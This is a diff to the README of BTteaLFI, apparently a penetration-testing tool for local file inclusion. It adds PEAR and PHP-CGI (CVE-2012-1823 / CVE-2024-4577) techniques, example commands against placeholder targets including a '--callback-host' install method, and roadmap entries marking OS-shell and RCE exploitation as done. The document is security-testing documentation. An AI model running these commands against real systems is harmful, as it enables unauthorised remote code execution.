@@ -1,7 +1,7 @@
 This project is licensed under the GNU General Public License v2.0 (GPLv2).
 See the 'LICENSE.txt' file for details.
 
-Current version: `v3.0#beta.04`, For the changelog, please see `ChangeLog.md`.
+Current version: `v3.0#beta.05`, For the changelog, please see `ChangeLog.md`.
 
 <div align="center">
 
@@ -28,7 +28,7 @@ Only supports Python 3.x versions
 ```
 $ python bttealfi.py -h
 
-     / ┳┓┏┳┓     ┓ ┏┓┳  v3.0#beta.04
+     / ┳┓┏┳┓     ┓ ┏┓┳  v3.0#beta.05
     /  ┣┫ ┃ ╋┏┓┏┓┃ ┣ ┃
  . /   ┻┛ ┻ ┗┗ ┗┻┗┛┻ ┻  https://github.com/BTtea/BTteaLFI
 
@@ -61,7 +61,7 @@ Testing:
   --prefix PREFIX       Specify prefix
   --suffix SUFFIX       Specify suffix
   --technique TECHNIQUE
-                        Specify testing techniques: AP, RP, PHP_F, ST, WRAP, RFI, SSRF, RC
+                        Specify testing techniques: AP, RP, PHP_F, ST, WRAP, RFI, SSRF, RC, PEAR, CGI
   --php-wrapper PHP_WRAPPER
                         Default test keywords for 'php://filter'
   --level {1,2,3}       File type detection level. Default: 1
@@ -173,6 +173,18 @@ Miscellaneous:
 
   `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --batch`
 
+* Exploit pearcmd.php (requires PHP Docker with register_argc_argv=On)
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --batch`
+
+  config-create method requires no outbound connection; install method needs `--callback-host`:
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --callback-host 192.168.1.100 --batch`
+
+* Test PHP CGI argument injection (CVE-2012-1823 / CVE-2024-4577)
+
+  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique CGI --batch`
+
 # Some demo screenshots
 #### Using debug parameters
 ![](data/img/debug.png)
@@ -199,13 +211,13 @@ That said, this project has not fully met my expectations. There are many featur
 * ~~Added detection techniques for various wrappers~~ ✅ v3.0#beta.03
 * ~~Add a new parameter `-r`~~ ✅ v3.0#beta.03
 * ~~Add a new parameter `--phpinfo`~~ ✅ v3.0#beta.04
-* Add a key parameter `--os-shell`
+* ~~Add a key parameter `--os-shell`~~ ✅ v3.0#beta.05
 * Extensions of the `--os-shell` feature:
-  * Exploit RCE for all detected techniques
-  * Detect and exploit pearcmd.php
-  * Detect and exploit CVE-2012-1823
-  * Detect and exploit CVE-2024-4577
-  * Detect and exploit CVE-2024-2961
+  * ~~Exploit RCE for all detected techniques~~ ✅ v3.0#beta.05
+  * ~~Detect and exploit pearcmd.php~~ ✅ v3.0#beta.05
+  * ~~Detect and exploit CVE-2012-1823~~ ✅ v3.0#beta.05
+  * ~~Detect and exploit CVE-2024-4577~~ ✅ v3.0#beta.05
+  * ~~Detect and exploit CVE-2024-2961~~ ✅ v3.0#beta.05 (detection + charset probe; full heap exploitation pending)
   * ~~Exploit phpinfo.php through race conditions~~ ✅ v3.0#beta.04
   * ~~Exploit Session Upload Progress via race conditions~~ ✅ v3.0#beta.04
 
